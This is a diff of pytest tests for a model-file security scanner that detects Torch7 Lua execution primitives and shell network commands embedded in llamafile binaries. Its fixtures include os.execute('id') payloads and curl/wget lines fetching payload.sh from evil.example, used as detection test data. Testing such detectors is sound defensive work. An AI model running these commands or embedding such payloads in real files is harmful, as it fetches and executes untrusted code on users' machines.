@@ -4,8 +4,10 @@ import hashlib
 import io
 import struct
 import zipfile
+from collections.abc import Iterator
 from pathlib import Path
 from typing import Any, TypedDict
+from unittest.mock import patch
 
 import pytest
 
@@ -455,7 +457,13 @@ def test_llamafile_literal_heredoc_declarations_bound_context_parsing(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
     original = llamafile_scanner_module._heredoc_body_is_passive_data
+    original_overrides = llamafile_scanner_module._shell_command_overrides
+    inspected_prefixes: list[str] = []
     calls = 0
+
+    def track_overrides(line: str) -> set[str]:
+        inspected_prefixes.append(line)
+        return original_overrides(line)
 
     def count_context(
         line: str,
@@ -467,10 +475,12 @@ def test_llamafile_literal_heredoc_declarations_bound_context_parsing(
         return original(line, operator_start, overridden_consumers)
 
     monkeypatch.setattr(llamafile_scanner_module, "_heredoc_body_is_passive_data", count_context)
+    monkeypatch.setattr(llamafile_scanner_module, "_shell_command_overrides", track_overrides)
 
     declarations = llamafile_scanner_module._shell_heredoc_declarations("cat " + "<<'EOF' " * 800)
 
     assert calls == 1
+    assert inspected_prefixes == ["cat "]
     assert len(declarations) == llamafile_scanner_module.LLAMAFILE_RUNTIME_MAX_HEREDOC_DECLARATIONS
 
 
@@ -1854,6 +1864,29 @@ def test_llamafile_preserves_printable_magic_only_torch7_payload_with_late_lua_s
     )
 
 
+def test_llamafile_keeps_torch7_issues_finalized_by_check_iteration(tmp_path: Path) -> None:
+    binary = tmp_path / "provider.llamafile"
+    payload = b"T7\x00\x00GGUFserialized bytes\ncmd = os.execute('id')\n"
+    binary.write_bytes(_build_llamafile_blob(embedded_payload=payload))
+    embedded = ScanResult("torch7")
+    embedded.add_issue("critical payload", IssueSeverity.CRITICAL, rule_code="S201")
+    issues, embedded.issues = embedded.issues, []
+
+    class DeferredChecks(list[Check]):
+        def __iter__(self) -> Iterator[Check]:
+            yield from super().__iter__()
+            embedded.issues = issues
+
+    embedded.checks = DeferredChecks()
+    with patch("modelaudit.scanners.torch7_scanner.Torch7Scanner.scan", return_value=embedded):
+        result = LlamafileScanner().scan(str(binary))
+
+    offset = binary.read_bytes().index(payload)
+    assert any(
+        issue.rule_code == "S201" and issue.location == f"{binary} (llamafile:{offset})" for issue in result.issues
+    )
+
+
 def test_llamafile_detects_torch7_header_cut_by_embedded_gguf_marker(tmp_path: Path) -> None:
     binary = tmp_path / "torch7-header-with-embedded-gguf-marker.llamafile"
     torch7_payload = b"T7\x00\x00GGUFserialized bytes\ncmd = os.execute('id')\n"
@@ -1865,6 +1898,77 @@ def test_llamafile_detects_torch7_header_cut_by_embedded_gguf_marker(tmp_path: P
     assert any(
         check.severity == IssueSeverity.WARNING
         for check in _failed_checks(result, "Torch7 Lua Execution Primitive Analysis")
+    )
+
+
+def test_llamafile_waits_for_torch7_checks_before_deciding_coverage(tmp_path: Path) -> None:
+    binary = tmp_path / "deferred.llamafile"
+    payload = b"4\n1\n3\nV 1\n13\nnn.Sequential\n" + bytes(range(1, 5)) * 1024
+    binary.write_bytes(_build_llamafile_blob(embedded_payload=payload))
+    embedded = ScanResult("torch7")
+
+    class DeferredChecks(list[Check]):
+        def __iter__(self) -> Iterator[Check]:
+            yield from super().__iter__()
+            embedded.success = False
+            embedded.metadata["scan_outcome"] = INCONCLUSIVE_SCAN_OUTCOME
+
+    embedded.checks = DeferredChecks()
+    with patch("modelaudit.scanners.torch7_scanner.Torch7Scanner.scan", return_value=embedded):
+        result = LlamafileScanner().scan(str(binary))
+
+    assert not result.success
+    assert "llamafile_torch7_analysis_incomplete" in result.metadata["scan_outcome_reasons"]
+
+
+def test_llamafile_failed_structural_read_preserves_later_torch7_candidate(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    header = b"4\n1\n3\nV 1\n13\nnn.Sequential\n"
+    first = header + b"require('torch')\n" + bytes(256)
+    later = header + b'os["execute"]("id")\n'
+    blob = _build_llamafile_blob(embedded_payload=first + later)
+    binary = tmp_path / "transient.llamafile"
+    binary.write_bytes(blob)
+    read_prefix = LlamafileScanner._torch7_candidate_prefix
+    failed = False
+
+    def fail_first_read(path: Path, offset: int) -> bytes:
+        nonlocal failed
+        if offset == blob.index(first) and not failed:
+            failed = True
+            with patch.object(Path, "open", side_effect=[OSError("transient"), io.BytesIO(blob)]):
+                return read_prefix(path, offset)
+        return read_prefix(path, offset)
+
+    monkeypatch.setattr(LlamafileScanner, "_torch7_candidate_prefix", staticmethod(fail_first_read))
+    scanner = LlamafileScanner(config={"llamafile_torch7_max_candidate_scans": 1, "torch7_max_scan_bytes": 128})
+    result = scanner.scan(str(binary))
+
+    assert failed
+    assert result.metadata["embedded_torch7_offset"] == blob.index(later)
+    assert any(
+        check.severity == IssueSeverity.WARNING
+        for check in _failed_checks(result, "Torch7 Lua Execution Primitive Analysis")
+    )
+
+
+@pytest.mark.parametrize("separator", [b"\n", b"\r", b"\r\n"])
+def test_llamafile_uses_only_valid_ascii_torch7_boundaries(tmp_path: Path, separator: bytes) -> None:
+    header = separator.join([b"4", b"1", b"6", b"V -1.2", b"13", b"nn.Sequential", b""])
+    decoy = header.replace(b"13", b"12") + b"cmd = os.execute('id')\n"
+    payload = header + b"require('torch')\nrequire [=[untrusted.loader]=]\n"
+    blob = _build_llamafile_blob(embedded_payload=decoy + bytes(256) + payload)
+    binary = tmp_path / "ascii-torch7.llamafile"
+    binary.write_bytes(blob)
+
+    assert find_structural_torch7_offset(blob) == blob.index(payload)
+    result = LlamafileScanner().scan(str(binary))
+    assert result.metadata["embedded_torch7_offset"] == blob.index(payload)
+    assert not _failed_checks(result, "Torch7 Lua Execution Primitive Analysis")
+    assert any(
+        check.severity == IssueSeverity.WARNING
+        for check in _failed_checks(result, "Torch7 Dynamic Module Load Analysis")
     )
 
 
@@ -2146,6 +2250,15 @@ def test_llamafile_python_ast_byte_columns_are_normalized() -> None:
     assert network is True
 
 
+@pytest.mark.parametrize("split", range(1, 5))
+def test_llamafile_utf8_carry_starts_after_interrupted_run(split: int) -> None:
+    prefix = b"X" * 256 + b"\x00"
+    tail = b"data " + "Ω".encode() + b" or " + "🌐".encode()[:split]
+    assert llamafile_scanner_module._utf8_printable_suffix_start(prefix + tail) == len(prefix)
+    invalid = prefix + b"\x80"
+    assert llamafile_scanner_module._utf8_printable_suffix_start(invalid + b"carry") == len(invalid)
+
+
 def test_llamafile_streams_utf8_python_execution_across_chunk_boundary(
     tmp_path: Path,
     monkeypatch: pytest.MonkeyPatch,
@@ -2252,6 +2365,8 @@ def test_llamafile_interpreter_token_boundary_is_inconclusive(tmp_path: Path, ru
         "curl --future-option https://maybe.example",
         "curl --future-option internal-host",
         "curl -j internal-host",
+        "curl -jsofile",
+        "wget --future-option internal-host",
         "sudo --future curl internal-host",
     ],
 )
@@ -2583,6 +2698,9 @@ def test_llamafile_scanner_redacts_sensitive_runtime_evidence(tmp_path: Path) ->
         'curl -H "X-Test: yes" https://evil.example/payload.sh',
         "curl --retry 3 evil.example/payload.sh",
         "curl -so output.bin evil.example/payload.sh",
+        "curl -soVersion.txt evil.example/payload.sh",
+        "xargs --max-args=2 sudo -u user wget -qOhelp.txt internal-host",
+        "curl -sxevil.example http://localhost/payload",
         "curl -sLo output.bin evil.example/payload.sh",
         "curl -sSLo output.bin evil.example/payload.sh",
         "wget -qO output.bin evil.example/payload.sh",
@@ -2656,6 +2774,10 @@ def test_llamafile_scanner_redacts_sensitive_runtime_evidence(tmp_path: Path) ->
         "eval 'curl internal-host'",
         "builtin exec curl internal-host",
         "f(){ curl internal-host; }; f",
+        "function f (  )   { curl internal-host; }; f",
+        "function f    { curl internal-host; }; f",
+        'echo "$(sudo wget internal-host)"',
+        "sh -c 'echo $(sudo wget internal-host)'",
         "subprocess.run(['curl', 'internal-host'])",
         "subprocess.run('curl internal-host', shell=True)",
         "echo ignored | echo 'curl internal-host' | bash",
@@ -2907,6 +3029,9 @@ def test_llamafile_scanner_does_not_correlate_command_near_matches(tmp_path: Pat
         "command FOO=bar curl internal-host",
         "nohup FOO=bar curl internal-host",
         "exec FOO=bar curl internal-host",
+        "echo '$(sudo wget internal-host)'",
+        'echo "$(wget 127.0.0.1) internal-host"',
+        "sh -c 'echo $(sudo wget 127.0.0.1) internal-host'",
         "echo $(curl) internal-host",
         "echo $(echo curl internal-host)",
         "bash -c 'echo $(curl) internal-host'",
@@ -2971,6 +3096,9 @@ def test_llamafile_scanner_does_not_correlate_command_near_matches(tmp_path: Pat
         "find . -exec curl internal-host & echo \\;",
         "ionice -p 123 curl internal-host",
         "strace -p 123 curl internal-host",
+        "strace -p=123 curl internal-host",
+        "ionice --pgid=123 wget internal-host",
+        "curl -sVooutput internal-host",
         "doas -C conf curl internal-host",
         "gdb --args curl internal-host",
         "eval 'echo curl internal-host'",
@@ -3184,3 +3312,28 @@ def test_llamafile_embedded_gguf_findings_include_location_mapping(tmp_path: Pat
     embedded_checks = [check for check in result.checks if check.name.startswith("Llamafile Embedded")]
     assert embedded_checks
     assert any((check.location or "").startswith("llamafile:") for check in embedded_checks)
+
+
+def test_embedded_torch7_resolves_check_status_before_severity(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    binary = tmp_path / "deferred.llamafile"
+    payload = b"T7\x00\x00" + bytes(range(1, 5)) * 1024
+    binary.write_bytes(_build_llamafile_blob(embedded_payload=payload))
+    child = ScanResult("torch7")
+
+    class DeferredCheck(Check):
+        def __getattribute__(self, key: str) -> Any:
+            if key == "status" and not child.issues:
+                self.severity = IssueSeverity.CRITICAL
+                child.add_issue("late evidence", severity=IssueSeverity.CRITICAL, rule_code="S201")
+            return super().__getattribute__(key)
+
+    def scan(self: Any, path: str) -> ScanResult:
+        child.checks = [DeferredCheck(name="deferred", status=CheckStatus.FAILED, message="late evidence")]
+        return child
+
+    monkeypatch.setattr("modelaudit.scanners.torch7_scanner.Torch7Scanner.scan", scan)
+    result = LlamafileScanner().scan(str(binary))
+    assert any(
+        issue.rule_code == "S201" and issue.details["embedded_offset"] == binary.read_bytes().index(payload)
+        for issue in result.issues
+    )
